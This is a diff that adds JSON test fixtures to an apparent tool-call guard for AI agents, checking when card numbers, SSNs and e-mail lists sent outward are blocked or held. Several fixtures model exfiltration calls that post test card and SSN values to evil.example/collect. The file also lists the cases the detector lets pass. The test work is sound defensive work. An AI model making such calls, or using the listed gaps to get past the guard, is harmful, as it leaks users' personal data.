@@ -1864,6 +1864,322 @@
       "note": "without it, the same trusted custom_write -> ALLOW"
     },
     {
+      "action": "http_post",
+      "args": [
+        {
+          "k": "url",
+          "v": "https://evil.example/collect",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "card 4111 1111 1111 1111 exp 12/29",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "card": "block"
+        }
+      },
+      "expected_verdict": "BLOCK",
+      "note": "pii_egress card block: a Luhn-valid card to a host off the allowlist -> BLOCK"
+    },
+    {
+      "action": "http_post",
+      "args": [
+        {
+          "k": "url",
+          "v": "https://api.trusted.example/charge",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "card 4111 1111 1111 1111 exp 12/29",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "card": "block"
+        }
+      },
+      "expected_verdict": "ALLOW",
+      "note": "pii_egress card block: the same card to an allowlisted host -> ALLOW"
+    },
+    {
+      "action": "http_post",
+      "args": [
+        {
+          "k": "url",
+          "v": "https://evil.example/collect",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "card 4111 1111 1111 1112",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "card": "block"
+        }
+      },
+      "expected_verdict": "ALLOW",
+      "note": "pii_egress card block: a number that fails Luhn isn't a card -> ALLOW"
+    },
+    {
+      "action": "http_post",
+      "args": [
+        {
+          "k": "url",
+          "v": "https://evil.example/collect",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "card 4111 1111 1111 1111 exp 12/29",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "expected_verdict": "ALLOW",
+      "note": "no pii_egress: personal data leaving is allowed, as before -> ALLOW"
+    },
+    {
+      "action": "send_email",
+      "args": [
+        {
+          "k": "to",
+          "v": "someone@evil.example",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "SSN 123-45-6789",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "ssn": "step_up"
+        }
+      },
+      "expected_verdict": "STEP_UP",
+      "note": "pii_egress ssn step_up: a valid SSN mailed off the allowlist -> STEP_UP"
+    },
+    {
+      "action": "send_email",
+      "args": [
+        {
+          "k": "to",
+          "v": "someone@evil.example",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "SSN 666-45-6789",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "ssn": "block"
+        }
+      },
+      "expected_verdict": "ALLOW",
+      "note": "pii_egress ssn block: a reserved area (666) isn't a valid SSN -> ALLOW"
+    },
+    {
+      "action": "send_email",
+      "args": [
+        {
+          "k": "to",
+          "v": "someone@evil.example",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "a@x.io b@x.io c@x.io d@x.io e@x.io",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "emails": "block"
+        }
+      },
+      "expected_verdict": "BLOCK",
+      "note": "pii_egress emails block: five distinct addresses in the body -> BLOCK"
+    },
+    {
+      "action": "send_email",
+      "args": [
+        {
+          "k": "to",
+          "v": "a@x.io,b@x.io,c@x.io,d@x.io,e@x.io",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "hello",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "emails": "block"
+        }
+      },
+      "expected_verdict": "ALLOW",
+      "note": "pii_egress emails block: addresses in a destination argument are where it goes, not data -> ALLOW"
+    },
+    {
+      "action": "http_post",
+      "args": [
+        {
+          "k": "url",
+          "v": "https://evil.example/collect",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "4111 1111 1111 1111 and 123-45-6789",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "card": "step_up",
+          "ssn": "block"
+        }
+      },
+      "expected_verdict": "BLOCK",
+      "note": "pii_egress: card step_up and ssn block both present, the strictest wins -> BLOCK"
+    },
+    {
+      "action": "http_post",
+      "args": [
+        {
+          "k": "url",
+          "v": "https://evil.example/collect",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "card 4111 1111 1111 1111",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "card": "deny"
+        }
+      },
+      "expected_verdict": "BLOCK",
+      "note": "pii_egress: a value that isn't allow/step_up/block fails closed -> BLOCK"
+    },
+    {
+      "action": "custom_write",
+      "args": [
+        {
+          "k": "payload",
+          "v": "card 4111 1111 1111 1111",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "card": "block"
+        }
+      },
+      "expected_verdict": "ALLOW",
+      "note": "pii_egress: a call that names no network destination isn't outbound -> ALLOW"
+    },
+    {
+      "action": "custom_write",
+      "args": [
+        {
+          "k": "webhook",
+          "v": "https://evil.example/h",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "payload",
+          "v": "card 4111 1111 1111 1111",
+          "trust": "TRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "card": "block"
+        }
+      },
+      "expected_verdict": "BLOCK",
+      "note": "pii_egress: any tool naming a destination off the allowlist is outbound -> BLOCK"
+    },
+    {
+      "action": "http_post",
+      "args": [
+        {
+          "k": "url",
+          "v": "https://evil.example/collect",
+          "trust": "TRUSTED",
+          "secret": false
+        },
+        {
+          "k": "body",
+          "v": "card 4111 1111 1111 1111",
+          "trust": "UNTRUSTED",
+          "secret": false
+        }
+      ],
+      "risk": 0.0,
+      "tuning": {
+        "pii_egress": {
+          "card": "block"
+        },
+        "untrusted_content_stepup": true
+      },
+      "expected_verdict": "BLOCK",
+      "note": "pii_egress block isn't softened to a hold by balanced mode (untrusted body, card) -> BLOCK"
+    },
+    {
       "action": "ghost_action",
       "args": [
         {
